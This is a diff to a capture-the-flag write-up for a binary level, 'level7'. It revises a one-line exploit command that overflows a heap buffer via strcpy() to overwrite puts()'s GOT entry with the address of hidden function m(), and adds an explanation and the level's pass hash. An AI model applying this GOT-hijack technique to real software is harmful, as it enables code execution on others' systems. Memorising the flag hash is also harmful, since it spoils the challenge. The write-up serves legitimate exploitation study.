@@ -315,42 +315,14 @@ This prevents the NULL pointer dereference.
 Run the exploit again:
 
 ```bash
-./level7 $(python -c 'print "00001111222233334444" + "\x28\x99\x04\x08"') $(python -c 'print "\xf4\x84\x04\x08"')
+./level7 $'00001111222233334444\x28\x99\x04\x08' $'\xf4\x84\x04\x08'
 ```
 
-Now:
+# Why this works
 
-- `fopen()` succeeds
-- `fgets()` completes safely
-- the program reaches `puts()`
-- execution jumps into `m`
+This exploit abuses a heap buffer overflow caused by copying oversized input into a small heap allocation using `strcpy()`. The overflow corrupts a pointer in an adjacent heap structure, giving the attacker an arbitrary write primitive. Using this primitive, the exploit overwrites the GOT entry for `puts()` with the address of a hidden function `m()`. When the program later calls `puts()`, execution is redirected into the attacker-controlled function.
 
----
-
-# Exploit Status Report
-
-| Exploit Stage | Status | Verification |
-|---|---|---|
-| Overflow Buffer 1 | Success | Padding correctly reached target pointer |
-| Overwrite Pointer 2 | Success | Struct 2 pointer changed to `0x08049928` |
-| GOT Hijack | Success | `puts@got.plt` overwritten with `0x080484f4` |
-| Trigger Function `m` | Success (after remediation) | Execution redirected successfully |
-
----
-
-# Summary of Results
-
-The heap overflow successfully corrupts the adjacent structure pointer.
-
-The arbitrary write primitive allows direct modification of the GOT.
-
-The `puts()` GOT entry is overwritten with the address of function `m`.
-
-Once environmental dependencies are satisfied, execution flow redirects into the hidden function, achieving arbitrary code execution.
-
-The exploit demonstrates:
-
-- heap buffer overflow exploitation
-- arbitrary write primitives
-- GOT hijacking
-- control flow redirection through dynamic linking abuse
+# Pass
+```text
+5684af5cb4c8679958be4abe6373147ab52d95768e047820bf382e44fa8d8fb9
+```
